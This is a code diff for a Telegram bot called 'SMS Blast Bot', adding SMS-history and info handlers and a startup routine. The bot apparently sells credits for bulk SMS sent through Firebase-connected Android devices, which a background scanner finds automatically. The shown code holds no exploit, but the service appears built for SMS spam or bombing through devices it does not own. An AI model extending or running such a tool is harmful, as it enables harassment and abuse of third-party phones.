+@R.callback_query(F.data == "user:sms_history")
+async def user_sms_history(cq: CallbackQuery, state: FSMContext):
+    d = load()
+    uid = cq.from_user.id
+    history = d.get("sms_history", {}).get(str(uid), [])[-10:]
+
+    if not history:
+        text = f"{em(EMOJI_GEAR, '📜')} <b>Your SMS History</b>\n\n<i>Abhi tak koi SMS send nahi kiya.</i>"
+    else:
+        lines = [f"{em(EMOJI_GEAR, '📜')} <b>Your SMS History</b> (Last 10)\n"]
+        for i, entry in enumerate(reversed(history), 1):
+            ts = fmt_time(entry.get("timestamp", 0))
+            num = entry.get("number", "Unknown")
+            msg_preview = entry.get("message", "")[:30]
+            status = entry.get("status", "unknown")
+            status_icon = em(EMOJI_CHECK, "✅") if status == "sent" else em(EMOJI_CROSS, "🛑") if status == "stopped" else em(EMOJI_WARNING, "⏳")
+            lines.append(f"{i}. [{ts}] {status_icon} <code>{mask_number(num)}</code> — {msg_preview}...")
+        text = "\n".join(lines)
+
+    await cq.message.edit_text(text, reply_markup=kb([(f"{sc('back')}", "user:home")]), parse_mode="HTML")
+
+
+@R.callback_query(F.data == "user:info")
+async def user_info(cq: CallbackQuery, state: FSMContext):
+    await cq.message.edit_text(
+        f"{em(EMOJI_GEAR, 'ℹ️')} <b>SMS Blast Bot {_VERSION}</b>\n\n"
+        f"{em(EMOJI_GEAR, '🤖')} Bot for sending bulk SMS via Firebase-connected Android devices.\n\n"
+        f"{em(EMOJI_CROWN, '👤')} Developer: <a href='{SUPER_ADMIN_LINK}'>{SUPER_ADMIN_NAME}</a>\n"
+        f"{em(EMOJI_BELL, '💬')} Support: Contact owner ({SUPER_ADMIN_NAME}) for any issues.\n\n"
+        f"<i>Bot use karne ke liye credits chahiye. Referral se free credits paayein!</i>",
+        reply_markup=kb([(f"{sc('back')}", "user:home")]),
+        parse_mode="HTML",
+        disable_web_page_preview=True
+    )
+
+
+@R.callback_query(F.data == "noop")
+async def noop(cq: CallbackQuery):
+    await cq.answer()
+
+
+# ================== MAIN ==================
+async def main():
+    bot = Bot(token=BOT_TOKEN)
+    dp = Dispatcher(storage=MemoryStorage())
+    dp.include_router(R)
+    me = await bot.get_me()
+    log.info(f"@{me.username} — SMS Blast Bot {_VERSION} started!")
+
+    scanner_task = asyncio.create_task(background_firebase_scanner(bot))
+    log.info("Background scanner task created")
+
+    try:
+        await bot.send_message(
+            MAIN_OWNER,
+            f"{em(EMOJI_ROCKET, '🚀')} <b>SMS Blast Bot {_VERSION} Online!</b>\n@{me.username}\n"
+            f"<code>{datetime.now().strftime('%Y-%m-%d %H:%M:%S')}</code>\n\n"
+            f"{em(EMOJI_GEAR, '🔄')} <b>Background Scanner:</b> Starting...\n"
+            f"{em(EMOJI_WARNING, '⏱')} Auto-Scan Interval: <b>1 minute</b>\n"
+            f"{em(EMOJI_CROSS, '🗑')} <b>Empty Firebase Auto-Remove:</b> 5 minutes\n"
+            f"{em(EMOJI_STAR, '👥')} <b>Per-User Sessions:</b> ENABLED\n"
+            f"{em(EMOJI_ROCKET, '🚀')} <b>Concurrent Users:</b> 1000+\n"
+            f"{em(EMOJI_LOCK, '🔒')} <b>Number Protection:</b> ENABLED\n"
+            f"{em(EMOJI_VIDEO, '📹')} <b>Video Section & Auto-Send:</b> ENABLED\n"
+            f"{em(EMOJI_MONEY, '💸')} <b>Credit Transfer:</b> ENABLED\n"
+            f"{em(EMOJI_MONEY, '💰')} <b>Deduct Credits All:</b> ENABLED\n"
+            f"{em(EMOJI_MONEY, '💳')} <b>Buy Credits with QR:</b> ENABLED\n"
+            f"{em(EMOJI_LOCK, '📢')} <b>Force Join Channels:</b> ENABLED\n"
+            f"👤 <b>Bot Owner:</b> {SUPER_ADMIN_NAME}",
+            parse_mode="HTML"
+        )
+    except Exception as e:
+        log.warning(f"Owner notify: {e}")
+
+    await dp.start_polling(bot, allowed_updates=dp.resolve_used_update_types())
+
 
 if __name__ == "__main__":
-    main()
+    asyncio.run(main())
